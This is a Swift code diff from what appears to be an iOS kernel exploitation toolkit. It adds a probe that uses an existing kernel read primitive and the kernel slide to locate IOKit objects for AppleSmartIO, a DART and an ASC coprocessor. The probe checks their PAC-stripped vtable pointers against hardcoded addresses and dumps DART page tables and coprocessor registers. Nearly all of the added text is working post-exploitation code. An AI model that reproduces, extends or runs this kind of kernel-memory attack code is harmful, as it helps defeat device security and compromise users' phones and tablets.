@@ -157,10 +157,7 @@ final class AGXUATProbe {
         emit(String(format: "kernbase=0x%llx slide=0x%llx", kernbase, slide))
 
         if focusOnly {
-            smartIOPortKobjectFind()
-            smartIODTClassProbe()
-            smartIODARTRoute()
-            smartIOAscRoute()
+            smartIOVptrConfirm()
             emit("FOCUS: done")
             return
         }
@@ -1210,6 +1207,118 @@ final class AGXUATProbe {
     /// +0x50 is ip_receiver (an ipc_space), not ip_kobject. Find the real
     /// ip_kobject by scanning the whole port for a field whose target's vptr
     /// equals a known kext vtable.
+    /// Confirm the real kobject/vtable using a raw mask instead of xpaci.
+    /// ipc_kobject_require_panic proves ip_kobject is at +0x50; IOKit vtables
+    /// are pacda-signed, so canonicalize(raw) is the correct comparison.
+    private func smartIOVptrConfirm() {
+        emit("CONF: start")
+        guard loadIOKit() else { emit("CONF: no IOKit"); return }
+        let slide = ds_get_kernel_slide()
+        let task = ds_get_our_task()
+        let expSmart = 0xffff_fff0_07d5_92d0 &+ slide
+        let expDart  = 0xffff_fff0_07d6_32d8 &+ slide
+        let expAsc   = 0xffff_fff0_07b3_2aa0 &+ slide
+
+        // AppleSmartIO
+        if let m = "AppleSmartIO".withCString({ ioServiceMatching?($0) }) {
+            let svc = ioServiceGetMatchingService?(0, m) ?? 0
+            if svc != 0 {
+                let port = task_get_ipc_port_object(task, svc)
+                let kraw = kread64(port &+ 0x50)
+                let kobj = canonicalize(kraw)
+                let vp = canonicalize(kread64(kobj))
+                emit(String(format: "CONF: SmartIO kraw=0x%llx kobj=0x%llx vp=0x%llx exp=0x%llx %@",
+                            kraw, kobj, vp, expSmart, vp == expSmart ? "MATCH" : "MISMATCH"))
+                if vp == expSmart {
+                    for off in [UInt64(0x90), 0x98, 0xa0, 0xa8, 0x838, 0x850] {
+                        let p = canonicalize(kread64(kobj &+ off))
+                        emit(String(format: "CONF: SmartIO+0x%llx = 0x%llx", off, p))
+                    }
+                }
+            }
+        }
+
+        // dart-sio AppleT8110DART
+        if let m = "AppleT8110DART".withCString({ ioServiceMatching?($0) }),
+           let getServices = ioServiceGetMatchingServices {
+            var iter: UInt32 = 0
+            if getServices(0, m, &iter) == 0 {
+                var seen = 0
+                while seen < 32 {
+                    let svc = ioIteratorNext?(iter) ?? 0
+                    if svc == 0 { break }
+                    seen += 1
+                    var pathBuf = [CChar](repeating: 0, count: 512)
+                    _ = "IOService".withCString { plane in
+                        ioRegistryEntryGetPath?(svc, plane, &pathBuf)
+                    }
+                    let path = pathBuf.withUnsafeBufferPointer { String(cString: $0.baseAddress!) }
+                    if path.contains("dart-sio") {
+                        let port = task_get_ipc_port_object(task, svc)
+                        let kraw = kread64(port &+ 0x50)
+                        let kobj = canonicalize(kraw)
+                        let vp = canonicalize(kread64(kobj))
+                        emit(String(format: "CONF: DART kraw=0x%llx kobj=0x%llx vp=0x%llx exp=0x%llx %@",
+                                    kraw, kobj, vp, expDart, vp == expDart ? "MATCH" : "MISMATCH"))
+                        if vp == expDart {
+                            let ninst = kread32(kobj &+ 0x9b4)
+                            let arr = canonicalize(kread64(kobj &+ 0xc98))
+                            emit(String(format: "CONF: DART ninst=0x%x arr=0x%llx", ninst, arr))
+                            if plausibleKernelVA(arr) && ninst > 0 && ninst < 32 {
+                                for i in 0..<Int(ninst) {
+                                    let pt = canonicalize(kread64(arr &+ UInt64(i * 0x20) &+ 0x10))
+                                    emit(String(format: "CONF: DART i%d pt=0x%llx", i, pt))
+                                }
+                            }
+                        }
+                        _ = ioObjectRelease?(svc)
+                        break
+                    }
+                    _ = ioObjectRelease?(svc)
+                }
+                _ = ioObjectRelease?(iter)
+            }
+        }
+
+        // AppleASCWrapV6 via the exact IOService path
+        if let fromPath = ioRegistryEntryFromPath {
+            let path = "IOService:/AppleARMPE/arm-io@10F00000/AppleT812xIO/sio@36400000/AppleASCWrapV6"
+            let entry = path.withCString { fromPath(0, $0) }
+            emit(String(format: "CONF: ASC entry=0x%x", entry))
+            if entry != 0 {
+                let port = task_get_ipc_port_object(task, entry)
+                let kraw = kread64(port &+ 0x50)
+                let kobj = canonicalize(kraw)
+                let vp = canonicalize(kread64(kobj))
+                emit(String(format: "CONF: ASC kraw=0x%llx kobj=0x%llx vp=0x%llx exp=0x%llx %@",
+                            kraw, kobj, vp, expAsc, vp == expAsc ? "MATCH" : "MISMATCH"))
+                if vp == expAsc {
+                    let regs = canonicalize(kread64(kobj &+ 0x100))
+                    emit(String(format: "CONF: ASC regs(+0x100)=0x%llx", regs))
+                    if regs >= 0xffff_fff0_0000_0000 {
+                        rawDumpWords(regs, 0x40, label: "CONF.regs")
+                        for off in [UInt64(0x1b46d), 0x1f46d, 0x0] {
+                            var buf = [UInt8](repeating: 0, count: 32)
+                            buf.withUnsafeMutableBytes { raw in
+                                ds_kread(regs &+ off, raw.baseAddress!, 32)
+                            }
+                            let printable = buf.allSatisfy { $0 == 0 || (32...126).contains($0) }
+                            if printable {
+                                let s = String(bytes: buf, encoding: .utf8) ?? ""
+                                emit("CONF: read +0x\(String(off, radix: 16)) = \"\(s)\"")
+                            } else {
+                                let hexs = buf.map { String(format: "%02x", $0) }.joined()
+                                emit("CONF: read +0x\(String(off, radix: 16)) = \(hexs)")
+                            }
+                        }
+                    }
+                }
+                _ = ioObjectRelease?(entry)
+            }
+        }
+        emit("CONF: done")
+    }
+
     private func smartIOPortKobjectFind() {
         emit("KO: start")
         guard loadIOKit() else { emit("KO: no IOKit"); return }
